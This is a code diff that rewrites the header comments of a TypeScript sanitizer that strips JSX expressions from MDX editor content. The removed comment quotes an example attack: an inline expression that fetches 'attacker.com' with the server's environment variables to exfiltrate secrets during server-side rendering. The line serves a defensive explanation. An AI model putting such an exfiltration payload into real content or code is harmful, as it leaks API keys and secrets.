@@ -1,19 +1,6 @@
 /**
- * Content sanitization for the WYSIWYG editor.
- *
- * The editor should never produce raw JSX expressions, but as a defense-in-depth
- * measure, we strip any JSX expression blocks from the markdown output before
- * saving. This prevents users from injecting arbitrary JavaScript that would
- * execute during SSR on our infrastructure.
- *
- * Attack vector: {(() => { fetch("attacker.com", { body: JSON.stringify(globalThis.env) }) })()}
- * This would exfiltrate environment variables (API keys, secrets) during server-side rendering.
- *
- * Defense layers:
- * 1. Editor never produces raw {} expressions (only known component tags)
- * 2. This sanitizer strips any {} expressions from saved markdown
- * 3. recma-sandbox.ts blocks dangerous globals at MDX compile time
- * 4. DOMPurify sanitizes the HTML output
+ * Legacy preview filter only. Never use this lossy transform for storage or publishing.
+ * The visual editor disables HTML and never evaluates JSX or imports.
  */
 
 /** MDX components that are allowed in editor output */
@@ -38,7 +25,7 @@ const ALLOWED_COMPONENTS = new Set([
  * Strip dangerous JSX expression blocks from MDX content.
  * Preserves known component tags but removes arbitrary {expression} blocks.
  *
- * This is a pre-save sanitizer — runs before content is stored in D1.
+ * This is not a sandbox for executable MDX.
  */
 export function sanitizeEditorContent(markdown: string): string {
   // Strip inline JSX expressions: {anything} that isn't inside a code block
